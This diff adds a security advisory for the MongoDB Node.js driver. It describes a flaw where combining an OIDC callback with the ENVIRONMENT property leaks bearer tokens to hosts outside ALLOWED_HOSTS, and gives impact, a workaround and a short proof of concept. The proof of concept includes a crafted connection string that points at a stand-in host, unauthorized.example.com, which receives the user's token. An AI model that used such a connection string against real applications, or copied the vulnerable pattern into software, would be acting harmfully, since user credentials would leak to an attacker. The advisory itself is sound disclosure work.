@@ -1,0 +1,49 @@
+MongoDB Node.js Driver: OIDC ENVIRONMENT confusion bypasses ALLOWED_HOSTS and leaks human-callback bearer tokens
+
+### Impact
+
+Node.js applications that accept connection strings from less trusted sources (e.g., the user) may share bearer tokens with the domain specified in the connection string, even if that domain is not allowed to receive these tokens.
+
+When constructing a `MongoClient`, a Node.js application may provide both an `OIDC_CALLBACK` (or `OIDC_HUMAN_CALLBACK`) and an `ENVIRONMENT`. In the situation where both a callback and environment are specified, tokens acquired from the callback may be inappropriately shared to the domain of the connection string, even if it is not in the list of `ALLOWED_HOSTS`.
+
+### Workarounds
+
+Applications that use `OIDC_CALLBACK` or `OIDC_HUMAN_CALLBACK` in affected versions can avoid this bearer token leak by refusing connection strings whose `authMechanismProperties` include `ENVIRONMENT`.
+
+### Proof of Concept
+
+When constructing a `MongoClient`:
+
+- `ENVIRONMENT` can be specified in either the connection string or the options object provided to the `MongoClient` constructor.
+- `OIDC_CALLBACK` and `OIDC_HUMAN_CALLBACK` can be specified only in the options object.
+
+Any combination of specifying both, whether in the connection string or options object, can lead to a situation where the acquired token is inappropriately shared.
+
+Below is a minimal example:
+
+```ts
+// BAD! DO NOT USE
+
+// connection string coming from a less-trusted source:
+// 'mongodb://unauthorized.example.com/?authMechanism=MONGODB-OIDC&authMechanismProperties=ENVIRONMENT:azure,TOKEN_RESOURCE:x'
+const uri = process.env.MONGODB_URI;
+
+const client = new MongoClient(uri, {
+  authMechanismProperties: {
+    
+    // get a token for the user (e.g. browser login)
+    OIDC_HUMAN_CALLBACK: async params => {
+      return { accessToken: await getUserToken(params) };
+    },
+    
+    // tokens acquired should only be shared with the following
+    ALLOWED_HOSTS: ['*.mongodb.net']
+  }
+});
+
+// token was shared to unauthorized.example.com
+```
+
+### Resources
+
+- https://jira.mongodb.org/browse/NODE-7887
